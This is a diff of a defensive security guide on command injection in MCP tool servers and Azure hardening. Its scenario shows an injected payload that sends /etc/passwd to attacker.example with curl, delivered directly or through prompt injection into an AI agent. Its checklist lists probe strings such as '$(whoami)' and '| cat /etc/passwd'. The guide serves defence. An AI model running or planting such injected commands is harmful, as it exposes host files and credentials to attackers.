@@ -7,11 +7,11 @@ risk: MCP05
 ## Key takeaways
 
 - Never build shell commands from untrusted input. Use argument arrays (`shell=False`) or language-native APIs.
-- Validate tool arguments server-side with JSON Schema 2020-12, allowlists, and canonicalized base-directory paths.
-- Run MCP servers as non-root users in minimal or distroless containers with read-only filesystems, seccomp or AppArmor, and resource limits.
-- Isolate untrusted code in [[cap:container-apps-dynamic-sessions-mcp]] and browsers in [[cap:foundry-browser-automation]].
-- Treat Azure AI Content Safety Prompt Shields as an additional signal, not a primary control.
-- Log secret-redacted tool calls to an immutable audit trail. Require human approval before destructive actions.
+- Validate tool arguments server-side with JSON Schema 2020-12, command and argument allowlists, and canonicalized paths in an allowlisted directory.
+- Run MCP servers as non-root users in minimal or distroless containers with read-only filesystems, seccomp or AppArmor, timeouts, and resource limits.
+- Isolate untrusted code in [[cap:container-apps-dynamic-sessions-mcp]] and browsers in [[cap:foundry-browser-automation]]. Keep opt-in code execution disabled unless reviewed.
+- Treat Azure AI Content Safety Prompt Shields as an additional signal, not a primary control against command injection.
+- Log tool calls with secret-redacted parameters to an immutable audit trail. Require human approval before destructive actions.
 
 ## Real-world scenario
 
@@ -21,13 +21,13 @@ risk: MCP05
 
     An MCP server provides a tool for searching log files. A user asks, "Search the logs for errors from yesterday." The MCP server builds `grep 'errors' /var/log/app.log`.
 
-    An attacker sends, directly or through prompt injection, "Search logs for `errors' /dev/null; curl --data-binary @/etc/passwd https://attacker.example; echo '`". The MCP server concatenates that input into a shell string and closes the quote. The operating system shell runs the injected command and exfiltrates the host's user list.
+    An attacker sends, directly or through prompt injection, "Search logs for `errors' /dev/null; curl --data-binary @/etc/passwd https://attacker.example; echo '`". The MCP server concatenates that input into a shell string, so the input closes the quote. The operating system shell runs the injected command and exfiltrates the host's user list.
 
     <!-- guide:seen-in-production -->
 
 ## Understanding the risk
 
-Command injection happens when untrusted input reaches a shell, interpreter, or evaluator without parameterization or validation. MCP servers that run local utilities, scripts, expressions, or file reads cross the trust boundary to the host operating system. Because AI agents build arguments from natural-language prompts and external documents, crafted input triggers arbitrary command execution.
+Command injection happens when untrusted input reaches a shell, interpreter, or evaluator without parameterization or validation. MCP servers that run local utilities, scripts, expressions, or file reads cross the trust boundary to the host operating system. Because AI agents build arguments from natural-language prompts and external documents, crafted input can trigger arbitrary command execution.
 
 On an MCP server, shell concatenation, `eval()`, `exec()`, or uncanonicalized paths let attackers break out of commands, run arbitrary commands, read environment secrets, or escape the process.
 
@@ -49,11 +49,11 @@ Input inspection alone cannot reliably prevent command injection. On Azure, laye
 | Additional prompt and document attack detection | [[svc:prompt-shields]] | [[status:prompt-shields-documents]] | Signal detection |
 | Outbound FQDN egress filtering | [[svc:azure-firewall]] | [[status:azure-firewall-fqdn]] | Network |
 
-**Secure execution in MCP servers.** Never concatenate untrusted input into shell commands or pass it to `shell=True`, `eval()`, `exec()`, or raw template engines. Run binaries with argument arrays (`subprocess.run([...], shell=False)` or `execFile`) and parameterized database or API queries. Validate arguments with JSON Schema 2020-12 (`additionalProperties: false`), strict command and argument allowlists, and canonicalized paths in an allowlisted base directory. Reject shell metacharacters, redirection, command chaining, wildcards, and command substitution. Review model-generated code and require human approval before destructive actions.
+**Secure execution in MCP servers.** Never concatenate untrusted input into shell commands or pass tool input to `shell=True`, `eval()`, `exec()`, or raw template engines. Run binaries with argument arrays (`subprocess.run([...], shell=False)` or `execFile`). Use parameterized database or API queries. Validate arguments with JSON Schema 2020-12 (`additionalProperties: false`), strict command and argument allowlists, and canonicalized paths in an allowlisted base directory. Reject shell metacharacters, redirection, command chaining, wildcards, and command substitution. Review model-generated code before it runs, and require human approval before destructive actions.
 
 **Container hardening and isolation.** Run tools as a non-root user with minimal permissions in minimal or distroless containers without shells or system utilities:
 
-- Block default access to host environment variables and secrets. Mount a read-only root filesystem with CPU, memory, and execution timeouts.
+- Block default access to host environment variables and secrets. Mount a read-only root filesystem. Enforce CPU, memory, and execution timeouts.
 - Restrict system calls and process spawning with seccomp or AppArmor profiles.
 - On Azure Kubernetes Service, set `securityContext.readOnlyRootFilesystem: true` per container and `securityContext.seccompProfile.type: RuntimeDefault` on the pod or container. On Linux nodes with Kubernetes 1.30 or later, set `securityContext.appArmorProfile.type: RuntimeDefault` on the pod or container.
 - Azure Container Apps blocks privileged containers and documents no per-container read-only root filesystem, seccomp, or AppArmor settings.
@@ -61,18 +61,18 @@ Input inspection alone cannot reliably prevent command injection. On Azure, laye
 **Managed Azure isolation.** Use managed sandboxes instead of a shared host:
 
 - Isolate untrusted code with [[cap:container-apps-dynamic-sessions-mcp]]. Set `isMCPServerApiKeyDisabled=true` and require Microsoft Entra ID authentication with audience `https://dynamicsessions.io` and the `Azure ContainerApps Session Executor` role. Key rotation through `rotateMCPServerCredentials` takes up to 5 minutes. Check [[cap:container-apps-mcp-2026-07-28]] before you require stateless 2026-07-28 behavior.
-- For Azure Playwright Workspaces browsers, use [[cap:foundry-browser-automation]]. Keep opt-in "Run JavaScript or Playwright code" tools disabled unless reviewed. For private websites through virtual network injection, use [[cap:foundry-browser-vnet-injection]].
+- Isolate browser automation in Azure Playwright Workspaces with [[cap:foundry-browser-automation]]. Keep opt-in "Run JavaScript or Playwright code" tools disabled unless reviewed. For private websites through virtual network injection, use [[cap:foundry-browser-vnet-injection]].
 - Use [[cap:windows-mcp-containment]]. Eligible local MCP servers run in a separate Windows agent session and agent user account. Keep the Windows testing option **Reduce protections for agent connectors** off outside isolated test devices.
 
 **Gateway validation.** [[svc:apim]] enforces authentication, token validation, and governance across all tools on an MCP server, not per tool. Use [[svc:ai-gateway]] for per-server tool allowlists and blocklists.
 
-**Additional inspection.** Enable [[cap:apim-mcp-content-safety]] as a pre-execution signal. From your agent pipeline, call [[cap:prompt-shields-documents]]. Do not rely on [[cap:foundry-guardrails-tool-response]] for MCP tool calls or responses.
+**Additional inspection.** Enable [[cap:apim-mcp-content-safety]] as a pre-execution signal, or call [[cap:prompt-shields-documents]] from your agent pipeline. Do not rely on [[cap:foundry-guardrails-tool-response]] for MCP tool calls or responses.
 
 <!-- guide:diagram mcp05-solution -->
 
 ### Network security
 
-Deploy MCP servers and sandboxes in an Azure Virtual Network without public inbound access. Route [[svc:apim]] traffic with your tier's virtual network option (see [[risk:MCP02]]). For [[svc:ai-gateway]], enable [[cap:ai-gateway-vnet-integration]]. Connect to backend data stores over Azure Private Link private endpoints.
+Deploy MCP servers and sandboxes in an Azure Virtual Network without public inbound access. Route client traffic through [[svc:apim]] with your tier's virtual network option (see [[risk:MCP02]]). For [[svc:ai-gateway]], enable [[cap:ai-gateway-vnet-integration]]. Connect to backend data stores over Azure Private Link private endpoints.
 
 Apply default-deny egress with network security groups and [[svc:azure-firewall]] FQDN filtering. Egress blocks stop post-exploitation commands like `curl attacker.example` from host file exfiltration or payload downloads. On Windows workstations, contained local MCP servers still reach the internet by default. Enforce endpoint firewall rules.
 
@@ -206,9 +206,9 @@ Use this checklist for design and pre-release reviews ([MCP implementation secur
 
 - [ ] Confirm no tool passes untrusted input to shell APIs (`os.system`, `subprocess` with `shell=True`, `exec`, `Process.Start`), evaluators (`eval`, `exec`, `new Function`), or unsafe templates (OWASP `MCP05:2025`, RCE review).
 - [ ] Send `; ls`, `$(whoami)`, and `| cat /etc/passwd` in every string argument and confirm the MCP server rejects them or treats them literally (`MCP05:2025`).
-- [ ] Confirm no tool deserializes untrusted input with `pickle.loads`, unsafe `yaml.load`, or `BinaryFormatter` (RCE review).
+- [ ] Confirm no tool deserializes untrusted input with `pickle.loads`, `yaml.load` without a safe loader, or `BinaryFormatter` (RCE review).
 - [ ] Verify external binaries use argument arrays (`shell=False`, `execFile`) and strict command and argument allowlists. Restrict canonicalized paths to an allowlisted directory (OWASP `MCP05:2025`, RCE review).
-- [ ] Confirm server-side JSON Schema 2020-12 validation with explicit types, bounds, enums, and `additionalProperties: false` (`MCP-04`). Bound `$ref` and composition depth (`MCP-11`).
+- [ ] Confirm server-side JSON Schema 2020-12 validation of every tool's arguments, with explicit types, bounds, enums, and `additionalProperties: false` (`MCP-04`). Bound `$ref` and composition depth (`MCP-11`).
 - [ ] Verify MCP client OAuth handlers validate authorization URLs, reject `javascript:`, `data:`, and `file:` schemes, and never open URLs through a shell (`MCP-08`).
 - [ ] Confirm remote MCP servers use a current, patched official MCP SDK (`MCP-05`).
 - [ ] Run MCP servers as non-root users in minimal or distroless containers with read-only filesystems and seccomp or AppArmor. Enforce resource limits and block default host-secret access (`MCP05:2025`).
